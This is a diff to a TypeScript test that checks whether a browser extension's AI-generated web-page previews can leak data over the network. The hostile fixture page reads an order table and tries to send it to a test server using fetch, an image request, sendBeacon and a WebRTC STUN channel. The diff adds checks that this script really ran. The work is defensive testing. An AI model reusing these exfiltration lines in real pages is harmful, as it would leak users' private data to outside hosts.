@@ -58,9 +58,9 @@ const d = encodeURIComponent(document.querySelector("table").innerText);
 fetch("${R}/fetch?d=" + d).catch(() => {});
 new Image().src = "${R}/image?d=" + d;
 navigator.sendBeacon && navigator.sendBeacon("${R}/beacon?d=" + d);
-window.cdnLoaded = typeof dayjs === "function";
 function rtc(PC, url) { try { const pc = new PC({ iceServers: [{ urls: url }] }); pc.createDataChannel(d.slice(0, 60)); pc.createOffer().then((o) => pc.setLocalDescription(o)); } catch {} }
 rtc(window.RTCPeerConnection, "${STUN}");
+document.body.dataset.attacked = "yes";
 </script></body></html>`;
 
 const ASK = "把这页的订单整理成一个网页给我";
@@ -87,7 +87,23 @@ let fatal: string | null = null;
 
 let panel = "";
 
+const attacked: Record<string, boolean> = {};
+
 const cardSel = `.artifact-card[data-filename="订单汇总.html"]`;
+
+const frames = async () => new Set((await rp.targets()).filter((t) => t.type === "iframe").map((t) => t.targetId));
+
+// WHY: silence proves nothing unless the page that tries to leak really ran.
+async function sawAttackRun(before: ReadonlySet<string>): Promise<void> {
+  await until(async () => {
+    for (const target of (await rp.targets()).filter((t) => t.type === "iframe" && !before.has(t.targetId))) {
+      const session = await rp.attach(target.targetId);
+      if (await rp.evaluate(session, 'document.body?.dataset.attacked === "yes"').catch(() => false)) return true;
+    }
+    return undefined;
+  }, 15_000, `${phase}：网页里的脚本跑起来`);
+  attacked[phase] = true;
+}
 
 try {
   const blank = await until(async () => (await rp.targets()).find((t) => t.type === "page" && t.url === "about:blank"), 10_000, "初始标签页");
@@ -106,12 +122,13 @@ try {
   await rp.pressEnter(panel);
   await until(async () => (await rp.evaluate(panel, `!!document.querySelector(${JSON.stringify(`${cardSel} .artifact-inline-toggle`)})`)) || undefined, 60_000, "出现网页卡片");
   await sleep(1500);
-  hits.length = 0;
 
   phase = "交互预览";
   clicks[phase] = Date.now() / 1000;
   await rp.evaluate(panel, `document.querySelector(${JSON.stringify(`${cardSel} .artifact-inline-toggle`)}).scrollIntoView({ block: "center" }); true`);
+  let before = await frames();
   await rp.click(panel, `${cardSel} .artifact-inline-toggle`);
+  await sawAttackRun(before);
   await sleep(4000);
   await rp.evaluate(panel, `document.querySelector(".artifact-inline-frame")?.scrollIntoView({ block: "center" }); true`);
   await sleep(300);
@@ -122,10 +139,12 @@ try {
   phase = "打开";
   clicks[phase] = Date.now() / 1000;
   const viewerPrefix = `chrome-extension://${rp.extensionId}/artifact-viewer.html`;
+  before = await frames();
   await rp.click(panel, `${cardSel} .artifact-open`);
   const viewer = await until(async () => (await rp.targets()).find((t) => t.type === "page" && t.url.startsWith(viewerPrefix)), 10_000, "查看页");
   const vs = await rp.attach(viewer.targetId);
   await rp.cdp.send("Page.enable", {}, vs);
+  await sawAttackRun(before);
   await sleep(4000);
   await rp.cdp.send("Target.activateTarget", { targetId: viewer.targetId });
   await rp.screenshot(vs, join(out, "2-open-viewer.png"));
@@ -145,9 +164,9 @@ try {
   stun.close();
 }
 
-const pass = !fatal && hits.length === 0;
+const pass = !fatal && hits.length === 0 && attacked["交互预览"] === true && attacked["打开"] === true;
 
-await writeFile(join(out, "summary.json"), JSON.stringify({ case: "artifact-network", status: pass ? "pass" : "fail", hits, clicks, fatal }, null, 2));
+await writeFile(join(out, "summary.json"), JSON.stringify({ case: "artifact-network", status: pass ? "pass" : "fail", hits, clicks, attacked, fatal }, null, 2));
 
 for (const h of hits) console.log(`[${h.phase}] ${h.channel.padEnd(7)} ${h.data.replace(/\s+/g, " ").slice(0, 80)}`);
 console.log(`${pass ? "PASS" : "FAIL"} artifact-network 收到 ${hits.length} 条 ${out}`);
